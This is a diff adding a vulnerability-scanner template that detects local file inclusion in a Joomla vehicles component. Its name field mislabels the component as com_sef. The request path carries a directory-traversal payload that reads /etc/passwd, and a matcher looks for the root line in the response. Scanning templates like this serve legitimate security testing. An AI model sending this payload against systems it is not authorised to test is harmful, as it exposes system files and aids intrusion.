@@ -1,0 +1,26 @@
+id: joomla-jvehicles-lfi
+info:
+  name: Joomla! Component com_sef - Local File Inclusion
+  severity: high
+  tags:
+  - joomla
+  - lfi
+  - edb
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/index.php?option=com_jvehicles&controller=../../../../../../../../../../etc/passwd%00'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:.*:0:0
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - joomla
